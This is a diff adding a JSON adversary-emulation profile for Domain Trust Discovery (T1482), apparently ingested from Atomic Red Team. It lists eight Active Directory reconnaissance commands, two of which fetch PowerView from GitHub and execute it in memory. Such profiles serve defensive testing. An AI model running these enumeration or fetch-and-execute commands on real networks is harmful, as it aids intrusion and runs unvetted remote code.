@@ -1,0 +1,86 @@
+{
+  "profile_id": "profile_t1482",
+  "name": "T1482: Domain Trust Discovery",
+  "tactical_phase": "Discovery",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1482.",
+  "technique_ids": [
+    "T1482"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1482",
+      "technique_name": "Domain Trust Discovery",
+      "name": "Windows - Discover domain trusts with dsquery",
+      "auto_generated_guid": "4700a710-c821-4e17-a3ec-9e4c81d6845f",
+      "executor": "command_prompt",
+      "command": "dsquery * -filter \"(objectClass=trustedDomain)\" -attr *\n"
+    },
+    {
+      "technique_id": "T1482",
+      "technique_name": "Domain Trust Discovery",
+      "name": "Windows - Discover domain trusts with nltest",
+      "auto_generated_guid": "2e22641d-0498-48d2-b9ff-c71e496ccdbe",
+      "executor": "command_prompt",
+      "command": "nltest /domain_trusts\nnltest /trusted_domains\n"
+    },
+    {
+      "technique_id": "T1482",
+      "technique_name": "Domain Trust Discovery",
+      "name": "Powershell enumerate domains and forests",
+      "auto_generated_guid": "c58fbc62-8a62-489e-8f2d-3565d7d96f30",
+      "executor": "powershell",
+      "command": "Import-Module \"PathToAtomicsFolder\\..\\ExternalPayloads\\PowerView.ps1\"\nGet-NetDomainTrust\nGet-NetForestTrust\nGet-ADDomain\nGet-ADGroupMember Administrators -Recursive\n([System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()).GetAllTrustRelationships()\n"
+    },
+    {
+      "technique_id": "T1482",
+      "technique_name": "Domain Trust Discovery",
+      "name": "Adfind - Enumerate Active Directory OUs",
+      "auto_generated_guid": "d1c73b96-ab87-4031-bad8-0e1b3b8bf3ec",
+      "executor": "command_prompt",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" -f (objectcategory=organizationalUnit) #{optional_args}\n"
+    },
+    {
+      "technique_id": "T1482",
+      "technique_name": "Domain Trust Discovery",
+      "name": "Adfind - Enumerate Active Directory Trusts",
+      "auto_generated_guid": "15fe436d-e771-4ff3-b655-2dca9ba52834",
+      "executor": "command_prompt",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" #{optional_args} -gcb -sc trustdmp\n"
+    },
+    {
+      "technique_id": "T1482",
+      "technique_name": "Domain Trust Discovery",
+      "name": "Get-DomainTrust with PowerView",
+      "auto_generated_guid": "f974894c-5991-4b19-aaf5-7cc2fe298c5d",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Get-DomainTrust -Verbose\n"
+    },
+    {
+      "technique_id": "T1482",
+      "technique_name": "Domain Trust Discovery",
+      "name": "Get-ForestTrust with PowerView",
+      "auto_generated_guid": "58ed10e8-0738-4651-8408-3a3e9a526279",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Get-ForestTrust -Verbose\n"
+    },
+    {
+      "technique_id": "T1482",
+      "technique_name": "Domain Trust Discovery",
+      "name": "TruffleSnout - Listing AD Infrastructure",
+      "auto_generated_guid": "ea1b4f2d-5b82-4006-b64f-f2845608a3bf",
+      "executor": "command_prompt",
+      "command": "\"#{trufflesnout_path}\" forest -n #{domain}\n\"#{trufflesnout_path}\" domain -n #{domain}\n"
+    }
+  ]
+}
